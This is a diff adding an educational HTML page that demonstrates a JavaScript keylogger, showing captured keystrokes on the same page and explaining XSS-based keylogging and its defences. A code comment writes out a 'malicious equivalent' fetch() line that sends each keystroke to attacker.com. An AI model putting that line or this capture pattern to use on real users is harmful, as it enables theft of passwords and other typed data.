@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>JavaScript Keylogger Demo – Educational</title>
+  <style>
+    body { font-family: Arial, sans-serif; max-width: 700px; margin: 40px auto; padding: 0 20px; background: #f5f5f5; }
+    h1 { color: #c0392b; }
+    .warning { background: #ffeeba; border: 1px solid #e0a800; border-radius: 6px; padding: 12px 16px; margin-bottom: 24px; }
+    label { font-weight: bold; display: block; margin-bottom: 6px; }
+    input[type="text"] { width: 100%; padding: 10px; font-size: 16px; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
+    #log-container { margin-top: 24px; }
+    #log { background: #1e1e1e; color: #00ff88; font-family: monospace; font-size: 14px;
+           padding: 14px; border-radius: 6px; min-height: 80px; white-space: pre-wrap; word-break: break-all; }
+    .key-display { display: inline-block; background: #2e2e2e; border: 1px solid #00ff88;
+                   border-radius: 3px; padding: 1px 5px; margin: 2px; font-size: 13px; color: #00ff88; }
+    button { margin-top: 10px; padding: 8px 18px; background: #c0392b; color: white;
+             border: none; border-radius: 4px; cursor: pointer; font-size: 14px; }
+    button:hover { background: #a93226; }
+    .explanation { background: white; border-left: 4px solid #c0392b; padding: 12px 16px;
+                   margin-top: 24px; border-radius: 0 6px 6px 0; }
+    .explanation h3 { margin-top: 0; }
+  </style>
+</head>
+<body>
+
+<h1>⚠ JavaScript Keylogger — Educational Demo</h1>
+
+<!--
+  SECURITY IMPLICATIONS (required comment):
+  ============================================================
+  A keylogger captures every keystroke made by the user.
+  In a legitimate context (like this demo), the log is shown
+  on the SAME page, purely for learning.
+
+  In a MALICIOUS context (e.g., injected via XSS), an attacker
+  could:
+    1. Silently capture usernames, passwords, credit card numbers.
+    2. Send captured data to a remote server using fetch() or
+       XMLHttpRequest without the victim noticing.
+    3. Persist via localStorage or cookies across sessions.
+
+  Defences against malicious keyloggers:
+    - Content Security Policy (CSP) headers block inline scripts.
+    - Input sanitization prevents XSS injection in the first place.
+    - Use HTTPS so traffic cannot be intercepted in transit.
+    - Password managers auto-fill without keyboard input, reducing
+      the usefulness of keyloggers.
+
+  This file is strictly for learning — do NOT deploy it to capture
+  data from real users.
+  ============================================================
+-->
+
+<div class="warning">
+  ⚠ <strong>Educational Use Only.</strong> This page demonstrates how JavaScript
+  can capture keystrokes. No data is sent anywhere — everything stays in your browser.
+</div>
+
+<label for="target-input">Type something in the field below:</label>
+<input type="text" id="target-input" placeholder="Start typing here..." autocomplete="off" />
+
+<div id="log-container">
+  <p><strong>Captured Keystrokes:</strong></p>
+  <div id="log">Waiting for input…</div>
+  <button onclick="clearLog()">Clear Log</button>
+</div>
+
+<div class="explanation">
+  <h3>How This Works</h3>
+  <p>
+    The script attaches an <code>addEventListener('keydown', ...)</code> listener to the
+    input field. Every time a key is pressed, the event's <code>key</code> property is
+    recorded and displayed below.
+  </p>
+  <p>
+    A real-world malicious keylogger would replace the <code>displayKey()</code> call with
+    a <code>fetch()</code> to an attacker-controlled server, silently exfiltrating your
+    keystrokes.
+  </p>
+</div>
+
+<script>
+  /*
+   * capturedKeys  – array storing each recorded keystroke
+   * logElement    – reference to the <div> that displays the log
+   */
+  const capturedKeys = [];
+  const logElement   = document.getElementById('log');
+  const inputField   = document.getElementById('target-input');
+
+  /**
+   * displayKey(key)
+   * Adds the keystroke to the capturedKeys array and updates the UI.
+   * In a malicious scenario this function would send `key` to a remote server.
+   */
+  function displayKey(key) {
+    // Store the captured key
+    capturedKeys.push(key);
+
+    // Render each captured key as a small "badge" in the log div
+    logElement.innerHTML = capturedKeys.map(k => {
+      // Make whitespace characters human-readable
+      const label = k === ' '  ? 'SPACE'
+                  : k === 'Enter' ? 'ENTER'
+                  : k === 'Backspace' ? '⌫'
+                  : k === 'Tab'  ? 'TAB'
+                  : k;
+      return `<span class="key-display">${escapeHtml(label)}</span>`;
+    }).join('');
+  }
+
+  /**
+   * escapeHtml(text)
+   * Prevents XSS when rendering key names inside innerHTML.
+   */
+  function escapeHtml(text) {
+    return text
+      .replace(/&/g, '&amp;')
+      .replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;');
+  }
+
+  /**
+   * clearLog()
+   * Resets the captured keys array and clears the display.
+   */
+  function clearLog() {
+    capturedKeys.length = 0;
+    logElement.innerHTML = 'Log cleared. Start typing…';
+  }
+
+  /*
+   * Event listener — fires on every keydown event inside the input field.
+   * `event.key` gives the logical key name (e.g., 'a', 'Enter', 'Backspace').
+   */
+  inputField.addEventListener('keydown', function(event) {
+    displayKey(event.key);
+    /*
+     * MALICIOUS EQUIVALENT (DO NOT USE):
+     *   fetch('https://attacker.com/log?key=' + encodeURIComponent(event.key));
+     * The above would silently transmit every keystroke to a remote server.
+     */
+  });
+</script>
+
+</body>
+</html>
